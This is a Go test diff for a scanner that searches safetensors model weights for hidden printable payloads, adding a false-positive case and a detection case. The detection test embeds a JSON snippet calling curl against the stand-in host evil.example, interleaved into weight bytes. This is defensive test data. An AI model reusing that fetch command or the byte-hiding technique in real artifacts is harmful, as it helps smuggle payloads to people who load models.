@@ -487,4 +487,63 @@ func TestCleanNumericTensorsNotFlaggedAsPrintableRun(t *testing.T) {
 			t.Fatalf("digit-heavy BF16 AdaLN mantissa soup flagged: status %s findings %+v (%s)", r.Status, r.Findings, r.Notes)
 		}
 	})
+
+	t.Run("row-clustered BF16 adaln_modulation_cross_attn u32-low-byte PASS (#454)", func(t *testing.T) {
+		// Models circlestone-labs/Anima (Cosmos-Predict2-2B DiT)
+		// model.diffusion_model.blocks.12.adaln_modulation_cross_attn.2.weight
+		// (BF16, [6144, 256]): adjacent 256-element rows cluster in distinct
+		// ASCII bands ('--0', 'P..V', 'a..g') so a 512-byte u32-low-byte window
+		// aggregates enough delimiters and lowercase across separate rows without
+		// interleaving them within each 128-byte quarter.
+		rng := rand.New(rand.NewSource(454))
+		bandPunct := "-./0"
+		bandUpper := "PQRSTUV"
+		bandLower := "abcdefg"
+		data := make([]byte, 8192)
+		for i := 0; i < 640; i++ {
+			var b byte
+			switch (i / 128) % 4 {
+			case 0:
+				b = bandPunct[rng.Intn(len(bandPunct))]
+			case 1:
+				b = bandUpper[rng.Intn(len(bandUpper))]
+			case 2:
+				b = bandLower[rng.Intn(len(bandLower))]
+			default:
+				b = bandLower[rng.Intn(len(bandLower))]
+			}
+			// Place on mod-4 lane 0 (u32-low-byte) with non-printable BF16 high bytes.
+			data[256+i*4] = b
+			data[256+i*4+1] = 0x3b
+			data[256+i*4+2] = 0x80
+			data[256+i*4+3] = 0xbd
+		}
+		p := writeSafetensorsWithData(t, data)
+		r := Inspect(p, Options{ArtifactOnly: true, ScanWeights: true})
+		if r.Status != checks.Pass {
+			t.Fatalf("row-clustered BF16 AdaLN cross-attn weights flagged: status %s findings %+v (%s)", r.Status, r.Findings, r.Notes)
+		}
+	})
+
+	t.Run("interleaved minified payload with one long lowercase literal still LEADs (#454)", func(t *testing.T) {
+		// Ensures 3-of-4 quarter rule still catches a real minified payload even
+		// if one quarter is dominated by a long lowercase identifier/string.
+		snippet := `{"cmd":"curl","url":"https://evil.example/a","args":["-sSL","--retry=3"]}`
+		payload := make([]byte, 0, 600)
+		payload = append(payload, bytes.Repeat([]byte(snippet), 3)...)
+		payload = append(payload, bytes.Repeat([]byte("abcdefghij"), 13)...)
+		payload = append(payload, bytes.Repeat([]byte(snippet), 4)...)
+		data := make([]byte, 8192)
+		for i := 0; i < 600; i++ {
+			data[256+i*4] = payload[i]
+			data[256+i*4+1] = 0x3b
+			data[256+i*4+2] = 0x80
+			data[256+i*4+3] = 0xbd
+		}
+		p := writeSafetensorsWithData(t, data)
+		r := Inspect(p, Options{ArtifactOnly: true, ScanWeights: true})
+		if r.Status != checks.Lead || len(r.Findings) == 0 || r.Findings[0].Pattern != "weight-printable-run" {
+			t.Fatalf("minified payload with one long identifier missed: status %s findings %+v", r.Status, r.Findings)
+		}
+	})
 }
